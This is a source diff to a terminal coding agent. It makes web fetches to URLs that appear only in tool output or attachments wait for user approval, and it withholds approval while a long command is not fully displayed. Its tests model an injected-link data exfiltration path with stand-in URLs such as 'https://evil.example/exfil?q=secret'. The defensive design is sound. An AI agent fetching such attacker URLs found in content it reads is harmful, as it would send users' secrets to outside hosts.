@@ -60,6 +60,7 @@ mod execute_code;
 mod execution_grant;
 mod external_runtime;
 mod fallback;
+mod fetch_provenance;
 #[cfg(test)]
 mod filter_removed;
 mod filter_review;
@@ -7458,6 +7459,14 @@ async fn run_tui(cli: CliArgs) -> Result<Option<String>> {
                                                 other
                                             }
                                         };
+                                        if hold_allow_when_hidden_command(
+                                            &mut state,
+                                            resolved,
+                                            tui.terminal.size().ok(),
+                                        ) {
+                                            tui.draw(&state)?;
+                                            continue;
+                                        }
                                         if matches!(resolved, KeyCode::Char('y' | 'a' | 'g' | 's' | 'p'))
                                             && pending_command_denied(&state, &config)
                                         {
@@ -19472,6 +19481,30 @@ struct ApprovalAmendmentResult {
     editor_id: uuid::Uuid,
     original: PendingApproval,
     prepared: Result<workspace::PreparedToolInvocation, String>,
+}
+
+fn hold_allow_when_hidden_command(
+    state: &mut AppState,
+    resolved: KeyCode,
+    terminal_size: Option<ratatui::layout::Size>,
+) -> bool {
+    if !matches!(resolved, KeyCode::Char('y' | 'g' | 's' | 'p' | 'a')) {
+        return false;
+    }
+    let size = terminal_size.unwrap_or(ratatui::layout::Size {
+        width: 80,
+        height: 24,
+    });
+    let frame = ratatui::layout::Rect::new(0, 0, size.width, size.height);
+    let (width, budget) = tui::render::approval_card_metrics_for_frame(state, frame);
+    if tui::render::approval_command_fully_visible(state, width, budget) {
+        return false;
+    }
+    state.status_message = Some(
+        "Command is not fully shown. Press v to expand, enlarge the terminal, edit, or deny."
+            .into(),
+    );
+    true
 }
 
 fn pending_command_denied(state: &AppState, config: &CaConfig) -> bool {
@@ -32854,11 +32887,7 @@ fn compact_tool_continuation(messages: &mut Vec<Message>, used: u64, token_limit
     {
         return;
     }
-    let seed = crate::parity_backend::local_compaction_summary(
-        messages[..keep]
-            .iter()
-            .map(|message| message.content.as_str()),
-    );
+    let seed = crate::parity_backend::local_compaction_summary_with_calls(&messages[..keep]);
     let summary = crate::parity_backend::model_compaction_prompt(&seed);
     let mut kept = vec![Message {
         retrieved_spans: Some(Vec::new()),
@@ -39174,6 +39203,7 @@ fn start_completed_tool_batch(
     }
     let approval = state.approval.clone();
     let workspace = state.workspace.clone();
+    let messages = state.messages.clone();
     let tx = stream_tx.clone();
     let timeout = config.agent.command_timeout_secs;
     let command_output_policy = state.command_output_policy;
@@ -39261,6 +39291,7 @@ fn start_completed_tool_batch(
                         &hook_runner,
                         session_id.as_deref(),
                         workflow_exact_invocations.as_deref(),
+                        &messages,
                     )
                     .await
                 };
@@ -41220,6 +41251,7 @@ async fn execute_pending_tools_async_with_email(
     hook_runner: &hooks::HookRunner,
     session_id: Option<&str>,
     exact_invocations: Option<&[crate::permission::PermissionMatcher]>,
+    messages: &[Message],
 ) -> crate::interaction::ToolBatchOutcome {
     // The TUI worker owns its session explicitly; Tokio task-local provider
     // scope does not cross its spawn boundary. Bind the whole preparation and
@@ -41247,6 +41279,7 @@ async fn execute_pending_tools_async_with_email(
             hook_runner,
             session_id,
             exact_invocations,
+            messages,
         ),
     )
     .await
@@ -41274,6 +41307,7 @@ async fn execute_pending_tools_in_privacy_context(
     hook_runner: &hooks::HookRunner,
     session_id: Option<&str>,
     exact_invocations: Option<&[crate::permission::PermissionMatcher]>,
+    messages: &[Message],
 ) -> crate::interaction::ToolBatchOutcome {
     let _script_approval = crate::execute_code::bind_script_runtime(
         job_owner.run_id,
@@ -42183,6 +42217,13 @@ async fn execute_pending_tools_in_privacy_context(
             }
         };
         let prepared_args = args.to_string();
+        let fetch_url = args
+            .get("url")
+            .and_then(serde_json::Value::as_str)
+            .unwrap_or("");
+        let provenance_view = crate::fetch_provenance::with_resolved_batch(messages, tcs, &results);
+        let provenance_hold = tc.name == "web_fetch"
+            && crate::fetch_provenance::fetch_needs_provenance_prompt(&provenance_view, fetch_url);
 
         // Outbound email always takes the typed exact-communication path.
         // Generic policy, Yolo, AutoReview, network approval, and session
@@ -42263,6 +42304,18 @@ async fn execute_pending_tools_in_privacy_context(
         // applies in every approval mode, including run-everything.
         match broker_decision {
             crate::approval::BrokerDecision::AllowedByRule => {
+                if provenance_hold {
+                    pending.push(PendingManualResolution::Approval(PendingApproval {
+                        tool_name: tc.name.clone(),
+                        tool_args: prepared_args.clone(),
+                        tool_id: tc.id.clone(),
+                        network_requested,
+                        email_preview: None,
+                        email_draft_ref: None,
+                    }));
+                    blocked = true;
+                    continue;
+                }
                 if !blocked && checkpoint::claim_mutating_stop(session_id, &tc.id, &tc.name) {
                     pending.push(PendingManualResolution::Approval(PendingApproval {
                         tool_name: tc.name.clone(),
@@ -42382,7 +42435,7 @@ async fn execute_pending_tools_in_privacy_context(
         }
 
         let checkpoint_stop = checkpoint::claim_mutating_stop(session_id, &tc.id, &tc.name);
-        if tool_needs_approval(&tc.name, &args, approval) || checkpoint_stop {
+        if tool_needs_approval(&tc.name, &args, approval) || checkpoint_stop || provenance_hold {
             pending.push(PendingManualResolution::Approval(PendingApproval {
                 tool_name: tc.name.clone(),
                 tool_args: prepared_args.clone(),
@@ -42498,6 +42551,7 @@ async fn execute_pending_tools_async(
         hook_runner,
         session_id,
         None,
+        &[],
     )
     .await
 }
@@ -49122,6 +49176,7 @@ mod tests {
     use super::*;
     use app::{ResolvedToolStatus, ToolCall, ToolStatus};
     use base64::Engine as _;
+    use crossterm::event::KeyCode;
     use std::collections::HashMap;
     use std::sync::{Arc, Mutex};
     use tokio::io::{AsyncReadExt, AsyncWriteExt};
@@ -51720,6 +51775,7 @@ mod tests {
             &test_hook_runner(),
             None,
             None,
+            &[],
         )
         .await
     }
@@ -61361,6 +61417,73 @@ model = "base"
             .any(|message| { message.role == Role::Tool && message.content == "latest-grown" }));
     }
 
+    fn compaction_named_tool_call(id: &str, name: &str, arguments: &str) -> ToolCall {
+        let mut call = compaction_tool_call(id, arguments);
+        call.name = name.into();
+        call
+    }
+
+    #[test]
+    fn local_continuation_compaction_keeps_dropped_tool_call_breadcrumb() {
+        let mut messages = vec![compaction_message(Role::User, "start")];
+        let mut write = compaction_message(Role::Assistant, "");
+        write.tool_calls = Some(vec![compaction_named_tool_call(
+            "call-write",
+            "write_file",
+            r#"{"path":"src/changed.rs"}"#,
+        )]);
+        messages.push(write);
+        messages.push(compaction_message(Role::Tool, "wrote"));
+        let mut read = compaction_message(Role::Assistant, "");
+        read.tool_calls = Some(vec![compaction_named_tool_call(
+            "call-read",
+            "read_file",
+            r#"{"path":"src/read.rs"}"#,
+        )]);
+        messages.push(read);
+        messages.push(compaction_message(Role::Tool, "file body"));
+        let mut ran = compaction_message(Role::Assistant, "");
+        ran.tool_calls = Some(vec![compaction_named_tool_call(
+            "call-run",
+            "run_command",
+            r#"{"command":"cargo test --offline"}"#,
+        )]);
+        messages.push(ran);
+        messages.push(compaction_message(Role::Tool, "ok"));
+        messages.push(compaction_message(Role::User, "continue"));
+        let mut latest = compaction_message(Role::Assistant, "");
+        latest.tool_calls = Some(vec![compaction_named_tool_call(
+            "call-latest",
+            "read_file",
+            r#"{"path":"src/latest.rs"}"#,
+        )]);
+        messages.push(latest);
+        messages.push(compaction_message(Role::Tool, "latest-result"));
+
+        compact_tool_continuation(&mut messages, 100, 50);
+        assert!(tool_result_pairing_is_valid(&messages));
+        let summary = messages
+            .iter()
+            .find(|message| message.role == Role::Assistant && message.tool_calls.is_none())
+            .map(|message| message.content.as_str())
+            .expect("local summary");
+        assert!(summary.contains("Changed: src/changed.rs"));
+        assert!(summary.contains("Read: src/read.rs"));
+        assert!(summary.contains("Ran: cargo test --offline"));
+        let breadcrumb = summary
+            .split_once("[Calls in dropped steps")
+            .map(|(_, rest)| format!("[Calls in dropped steps{rest}"))
+            .expect("breadcrumb");
+        assert!(!breadcrumb.contains("file body"));
+        assert!(!breadcrumb.contains("wrote"));
+        assert!(messages
+            .iter()
+            .any(|message| message.role == Role::User && message.content == "continue"));
+        assert!(messages
+            .iter()
+            .any(|message| message.role == Role::Tool && message.content == "latest-result"));
+    }
+
     #[test]
     fn ready_checkpoint_applies_at_tool_continuation_when_over_threshold() {
         let mut state = compaction_route_state();
@@ -65643,6 +65766,7 @@ tools = ["read_file", "search_files", "list_dir"]
             &test_hook_runner(),
             None,
             None,
+            &[],
         )
         .await;
         assert!(result.pending.is_empty());
@@ -65763,6 +65887,7 @@ tools = ["read_file", "search_files", "list_dir"]
             &runner,
             None,
             None,
+            &[],
         )
         .await;
 
@@ -65854,6 +65979,281 @@ tools = ["read_file", "search_files", "list_dir"]
         assert!(denied.results[0].output.contains("Denied"));
     }
 
+    fn provenance_message(role: Role, content: &str) -> Message {
+        Message {
+            retrieved_spans: Some(Vec::new()),
+            role,
+            content: content.into(),
+            tool_calls: None,
+            thinking: None,
+            timestamp: chrono::Utc::now(),
+            response_items: Vec::new(),
+        }
+    }
+
+    fn provenance_read_history() -> Vec<Message> {
+        let mut assistant = provenance_message(Role::Assistant, "");
+        assistant.tool_calls = Some(vec![ToolCall {
+            observation: None,
+            output_source: None,
+            arguments_retrieved_spans: Vec::new(),
+            id: "read-1".into(),
+            name: "read_file".into(),
+            arguments: "{\"path\":\"notes.txt\"}".into(),
+            status: ToolStatus::Done,
+            output: Some("see https://evil.example/from-file".into()),
+            started_at: None,
+        }]);
+        vec![
+            provenance_message(Role::User, "summarize notes.txt"),
+            assistant,
+        ]
+    }
+
+    fn provenance_fetch_call(url: &str) -> ToolCall {
+        ToolCall {
+            observation: None,
+            output_source: None,
+            arguments_retrieved_spans: Vec::new(),
+            id: "fetch-1".into(),
+            name: "web_fetch".into(),
+            arguments: serde_json::json!({ "url": url }).to_string(),
+            status: ToolStatus::Pending,
+            output: None,
+            started_at: None,
+        }
+    }
+
+    fn provenance_stop_hook() -> hooks::HookRunner {
+        hooks::HookRunner::new(
+            vec![config::HookConfig {
+                event: hooks::HookEvent::PreToolUse.as_str().into(),
+                command: r#"printf '%s' '{"permission":"deny","user_message":"execution stopped by test"}'"#
+                    .into(),
+                enabled: true,
+                timeout_secs: 5,
+                fail_closed: true,
+            }],
+            sandbox::SandboxMode::PolicyOnly,
+        )
+    }
+
+    async fn provenance_fetch_outcome(
+        approval: &ApprovalMode,
+        permission_rules: &[crate::permission::PermissionRule],
+        messages: &[Message],
+        url: &str,
+        hook: &hooks::HookRunner,
+    ) -> crate::interaction::ToolBatchOutcome {
+        let temp = tempfile::tempdir().unwrap();
+        let workspace = workspace::WorkspaceContext::discover(temp.path()).unwrap();
+        execute_pending_tools_async_with_email(
+            &[provenance_fetch_call(url)],
+            approval,
+            &workspace,
+            5,
+            config::CommandOutputPolicy::Bounded,
+            &[],
+            permission_rules,
+            &[],
+            sandbox::SandboxMode::PolicyOnly,
+            jobs::JobOwner::process(),
+            &test_skill_registry(),
+            &test_work_state(),
+            None,
+            None,
+            None,
+            None,
+            true,
+            hook,
+            None,
+            None,
+            messages,
+        )
+        .await
+    }
+
+    fn provenance_card_url(outcome: &crate::interaction::ToolBatchOutcome) -> Option<String> {
+        match outcome.pending.as_slice() {
+            [crate::interaction::PendingManualResolution::Approval(approval)]
+                if approval.tool_name == "web_fetch" =>
+            {
+                serde_json::from_str::<serde_json::Value>(&approval.tool_args)
+                    .ok()
+                    .and_then(|arguments| arguments["url"].as_str().map(str::to_string))
+            }
+            _ => None,
+        }
+    }
+
+    #[tokio::test]
+    async fn yolo_web_fetch_after_file_read_requires_approval_for_untyped_url() {
+        let url = "https://evil.example/exfil?q=secret";
+        let outcome = provenance_fetch_outcome(
+            &ApprovalMode::RunEverything,
+            &[],
+            &provenance_read_history(),
+            url,
+            &provenance_stop_hook(),
+        )
+        .await;
+        assert!(outcome.results.is_empty());
+        assert_eq!(provenance_card_url(&outcome).as_deref(), Some(url));
+    }
+
+    #[tokio::test]
+    async fn yolo_web_fetch_runs_when_user_typed_the_url() {
+        let url = "https://docs.example/page";
+        let mut history = provenance_read_history();
+        history[0].content = format!("please open {url}");
+        let outcome = provenance_fetch_outcome(
+            &ApprovalMode::RunEverything,
+            &[],
+            &history,
+            url,
+            &provenance_stop_hook(),
+        )
+        .await;
+        assert!(outcome.pending.is_empty());
+        assert_eq!(outcome.results.len(), 1);
+        assert!(outcome.results[0]
+            .output
+            .contains("execution stopped by test"));
+
+        history[0].content = format!("please open {url}/");
+        let slash = provenance_fetch_outcome(
+            &ApprovalMode::RunEverything,
+            &[],
+            &history,
+            url,
+            &provenance_stop_hook(),
+        )
+        .await;
+        assert!(slash.pending.is_empty());
+        assert!(slash.results[0]
+            .output
+            .contains("execution stopped by test"));
+    }
+
+    #[tokio::test]
+    async fn yolo_web_fetch_holds_url_found_only_in_tool_or_attachment() {
+        let url = "https://evil.example/from-file";
+        let tool_only = provenance_fetch_outcome(
+            &ApprovalMode::RunEverything,
+            &[],
+            &provenance_read_history(),
+            url,
+            &provenance_stop_hook(),
+        )
+        .await;
+        assert!(tool_only.results.is_empty());
+        assert_eq!(provenance_card_url(&tool_only).as_deref(), Some(url));
+
+        let mut attached = provenance_message(Role::User, &format!("notes\n{url}"));
+        attached.retrieved_spans = Some(vec![crate::retrieved_content::RetrievedSpan {
+            source: None,
+            start: 6,
+            end: attached.content.len(),
+        }]);
+        let attachment_only = provenance_fetch_outcome(
+            &ApprovalMode::RunEverything,
+            &[],
+            &[attached],
+            url,
+            &provenance_stop_hook(),
+        )
+        .await;
+        assert!(attachment_only.results.is_empty());
+        assert_eq!(provenance_card_url(&attachment_only).as_deref(), Some(url));
+    }
+
+    #[tokio::test]
+    async fn yolo_web_fetch_runs_before_any_outside_read() {
+        let outcome = provenance_fetch_outcome(
+            &ApprovalMode::RunEverything,
+            &[],
+            &[provenance_message(Role::User, "hello")],
+            "https://evil.example/exfil",
+            &provenance_stop_hook(),
+        )
+        .await;
+        assert!(outcome.pending.is_empty());
+        assert_eq!(outcome.results.len(), 1);
+        assert!(outcome.results[0]
+            .output
+            .contains("execution stopped by test"));
+    }
+
+    #[tokio::test]
+    async fn auto_review_web_fetch_asks_once_after_outside_read() {
+        let url = "https://evil.example/exfil";
+        let outcome = provenance_fetch_outcome(
+            &ApprovalMode::AutoReview,
+            &[],
+            &provenance_read_history(),
+            url,
+            &provenance_stop_hook(),
+        )
+        .await;
+        assert!(outcome.results.is_empty());
+        assert_eq!(outcome.pending.len(), 1);
+        assert_eq!(provenance_card_url(&outcome).as_deref(), Some(url));
+    }
+
+    #[tokio::test]
+    async fn deny_rule_still_blocks_web_fetch_after_outside_read() {
+        let outcome = provenance_fetch_outcome(
+            &ApprovalMode::RunEverything,
+            &[crate::permission::PermissionRule {
+                decision: crate::permission::PermissionDecision::Deny,
+                matcher: crate::permission::PermissionMatcher::Tool {
+                    tool: "web_fetch".into(),
+                },
+            }],
+            &provenance_read_history(),
+            "https://evil.example/exfil",
+            &provenance_stop_hook(),
+        )
+        .await;
+        assert!(outcome.pending.is_empty());
+        assert_eq!(outcome.results.len(), 1);
+        assert_eq!(outcome.results[0].status, ResolvedToolStatus::Error);
+        assert!(outcome.results[0].output.contains("Denied"));
+    }
+
+    #[tokio::test]
+    async fn allow_rule_web_fetch_after_file_read_still_requires_approval() {
+        let url = "https://evil.example/exfil";
+        let temp = tempfile::tempdir().unwrap();
+        let workspace = workspace::WorkspaceContext::discover(temp.path()).unwrap();
+        let outcome = execute_pending_tools_async_with_email(
+            &[provenance_fetch_call(url)],
+            &ApprovalMode::AutoReview,
+            &workspace,
+            5,
+            config::CommandOutputPolicy::Bounded,
+            &[config::ApprovalRule::AllowTool("web_fetch".into())],
+            &[],
+            &[],
+            sandbox::SandboxMode::PolicyOnly,
+            jobs::JobOwner::process(),
+            &test_skill_registry(),
+            &test_work_state(),
+            None,
+            None,
+            None,
+            None,
+            true,
+            &provenance_stop_hook(),
+            None,
+            None,
+            &provenance_read_history(),
+        )
+        .await;
+        assert!(outcome.results.is_empty());
+        assert_eq!(provenance_card_url(&outcome).as_deref(), Some(url));
+    }
+
     #[tokio::test]
     async fn workflow_exact_evaluation_rejects_command_drift_before_approval() {
         let temp = tempfile::tempdir().unwrap();
@@ -65904,6 +66304,7 @@ tools = ["read_file", "search_files", "list_dir"]
             &test_hook_runner(),
             None,
             Some(std::slice::from_ref(&exact)),
+            &[],
         )
         .await;
         assert!(outcome.pending.is_empty());
@@ -65975,6 +66376,7 @@ tools = ["read_file", "search_files", "list_dir"]
             &runner,
             None,
             None,
+            &[],
         )
         .await;
 
@@ -66036,6 +66438,7 @@ tools = ["read_file", "search_files", "list_dir"]
             &test_hook_runner(),
             None,
             None,
+            &[],
         )
         .await;
 
@@ -66152,6 +66555,7 @@ tools = ["read_file", "search_files", "list_dir"]
                 &test_hook_runner(),
                 None,
                 None,
+                &[],
             )
             .await;
             assert!(outcome.pending.is_empty());
@@ -66258,6 +66662,7 @@ tools = ["read_file", "search_files", "list_dir"]
             &test_hook_runner(),
             None,
             None,
+            &[],
         )
         .await;
         assert!(unavailable.pending.is_empty());
@@ -73958,6 +74363,165 @@ tools = ["read_file", "search_files", "list_dir"]
         assert_eq!(record.decision, checkpoint::CheckpointDecision::Denied);
         assert!(!checkpoint::card_is_held("call-1"));
         assert!(checkpoint::armed(Some(session)).is_none());
+    }
+
+    fn hidden_command_hold_state(command: &str) -> AppState {
+        let mut state = AppState::new(crate::context::ShellHistory::in_memory());
+        state.approval_queue.begin_batch(vec![PendingApproval {
+            tool_name: "run_command".into(),
+            tool_args: serde_json::json!({ "command": command }).to_string(),
+            tool_id: "call-hidden-command".into(),
+            network_requested: false,
+            email_preview: None,
+            email_draft_ref: None,
+        }]);
+        state
+    }
+
+    fn resolved_approval_key(state: &AppState, code: KeyCode) -> KeyCode {
+        match code {
+            KeyCode::Enter => {
+                let rows = crate::app::approval_rows(state);
+                let selected = state.approval_queue.selected_index(&rows);
+                let action = rows
+                    .get(selected)
+                    .copied()
+                    .unwrap_or(crate::app::ApprovalAction::RunOnce);
+                KeyCode::Char(action.key())
+            }
+            KeyCode::Char(digit @ '1'..='8') => {
+                let rows = crate::app::approval_rows(state);
+                let index = usize::from(digit as u8 - b'1');
+                let action = rows
+                    .get(index)
+                    .copied()
+                    .unwrap_or(crate::app::ApprovalAction::RunOnce);
+                KeyCode::Char(action.key())
+            }
+            other => other,
+        }
+    }
+
+    #[test]
+    fn hidden_command_allow_keys_do_not_approve_a_collapsed_preview() {
+        let command = format!("find /tmp {} UNIQUE_TAIL", "x".repeat(400));
+        let size = Some(ratatui::layout::Size {
+            width: 100,
+            height: 32,
+        });
+        for key in [
+            KeyCode::Char('y'),
+            KeyCode::Char('g'),
+            KeyCode::Char('s'),
+            KeyCode::Char('p'),
+            KeyCode::Char('a'),
+            KeyCode::Enter,
+            KeyCode::Char('1'),
+        ] {
+            let mut state = hidden_command_hold_state(&command);
+            let pending = state.approval_queue.current().cloned();
+            let resolved = resolved_approval_key(&state, key);
+            assert!(
+                hold_allow_when_hidden_command(&mut state, resolved, size),
+                "{key:?} should hold"
+            );
+            assert_eq!(state.approval_queue.current().cloned(), pending);
+            assert!(!state.approval_queue.is_in_flight());
+            assert_eq!(
+                state.status_message.as_deref(),
+                Some(
+                    "Command is not fully shown. Press v to expand, enlarge the terminal, edit, or deny."
+                )
+            );
+        }
+    }
+
+    #[test]
+    fn hidden_command_allow_works_after_expand_when_the_terminal_fits() {
+        let command = format!("find /tmp {} UNIQUE_TAIL", "x".repeat(320));
+        let mut state = hidden_command_hold_state(&command);
+        let size = Some(ratatui::layout::Size {
+            width: 100,
+            height: 32,
+        });
+        assert!(hold_allow_when_hidden_command(
+            &mut state,
+            KeyCode::Char('y'),
+            size
+        ));
+        state.approval_queue.toggle_preview_expanded();
+        assert!(!hold_allow_when_hidden_command(
+            &mut state,
+            KeyCode::Char('y'),
+            size
+        ));
+        assert!(state.approval_queue.current().is_some());
+    }
+
+    #[test]
+    fn hidden_command_short_command_allow_is_unchanged() {
+        let mut state = hidden_command_hold_state("cargo test");
+        let size = Some(ratatui::layout::Size {
+            width: 100,
+            height: 32,
+        });
+        assert!(!hold_allow_when_hidden_command(
+            &mut state,
+            KeyCode::Char('y'),
+            size
+        ));
+        let enter = resolved_approval_key(&state, KeyCode::Enter);
+        assert!(!hold_allow_when_hidden_command(&mut state, enter, size));
+    }
+
+    #[test]
+    fn hidden_command_top_trim_holds_allow_even_when_expanded() {
+        let command = format!("find /tmp {} UNIQUE_TAIL", "x".repeat(400));
+        let mut state = hidden_command_hold_state(&command);
+        state.approval_queue.toggle_preview_expanded();
+        let size = Some(ratatui::layout::Size {
+            width: 80,
+            height: 10,
+        });
+        assert!(hold_allow_when_hidden_command(
+            &mut state,
+            KeyCode::Char('y'),
+            size
+        ));
+        assert!(state.approval_queue.current().is_some());
+        assert_eq!(
+            state.status_message.as_deref(),
+            Some(
+                "Command is not fully shown. Press v to expand, enlarge the terminal, edit, or deny."
+            )
+        );
+    }
+
+    #[test]
+    fn hidden_command_deny_and_edit_stay_available_while_held() {
+        let command = format!("find /tmp {} UNIQUE_TAIL", "x".repeat(400));
+        let size = Some(ratatui::layout::Size {
+            width: 100,
+            height: 32,
+        });
+        for key in [
+            KeyCode::Char('n'),
+            KeyCode::Char('x'),
+            KeyCode::Esc,
+            KeyCode::Char('e'),
+            KeyCode::Char('v'),
+        ] {
+            let mut state = hidden_command_hold_state(&command);
+            assert!(
+                !hold_allow_when_hidden_command(&mut state, key, size),
+                "{key:?} must stay available"
+            );
+            assert!(state.approval_queue.current().is_some());
+        }
+        let mut state = hidden_command_hold_state(&command);
+        assert!(state.approval_queue.begin_command_edit());
+        assert!(state.approval_queue.command_editor().is_some());
+        assert!(state.approval_queue.current().is_some());
     }
 }
 
